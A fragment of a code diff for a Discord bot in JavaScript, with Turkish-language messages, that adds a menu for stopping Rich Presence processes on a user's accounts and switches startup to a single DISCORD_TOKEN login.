+              value: index.toString(),
+              description: 'Bu hesabın RPC-sini durdur',
+              emoji: '❌'
+            }))
+          ]);
+        return interaction.reply({ content: 'RPC durdurmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
+      }
+
+      if (interaction.isStringSelectMenu() && cid === `${p}_select_stop_rpc_account`) {
+        const selectedValue = interaction.values[0];
+        const userRPCs = activeRPCs.get(userId) || [];
+        if (selectedValue === 'all_accounts') {
+          for (const rpcItem of userRPCs) {
+            if (rpcItem && typeof rpcItem.stop === 'function') rpcItem.stop();
+          }
+          activeRPCs.set(userId, []);
+          return interaction.update({ content: '🛑 Hesaplarınızdaki bütün aktif RPC süreçleri durduruldu.', components: [] });
+        }
+        const index = parseInt(selectedValue, 10);
+        const removedRPC = userRPCs.splice(index, 1)[0];
+        if (removedRPC && typeof removedRPC.stop === 'function') removedRPC.stop();
+        activeRPCs.set(userId, userRPCs);
+        return interaction.update({
+          content: `🛑 **${removedRPC ? `${removedRPC.name} (${removedRPC.username})` : 'Seçilen hesap'}** için aktif RPC durduruldu.`,
+          components: []
+        });
+      }
+    }
+  } catch (err) {
+    console.error(`[${title}] Interaction hatası:`, err);
+    if (!interaction.replied && !interaction.deferred) {
+      await interaction.reply({ content: '❌ İşlem sırasında bir hata oluştu.', ephemeral: true }).catch(() => {});
+    }
   }
-  createBotInstance(cfg, token);
-  startedBots++;
-}
+});
 
-if (startedBots === 0) {
-  console.error('❌ HATA: Heç bir bot tokeni (TOKEN_SPAM, TOKEN_VOICE, TOKEN_HYPESQUAD, TOKEN_REPLY, TOKEN_CUSTOM_RPC, TOKEN_READY_RPC) tapılmadı!');
+if (!process.env.DISCORD_TOKEN) {
+  console.error('❌ HATA: DISCORD_TOKEN environment değişkeni bulunamadı! Render panelinden ekleyin.');
   process.exit(1);
 }
+
+client.login(process.env.DISCORD_TOKEN);
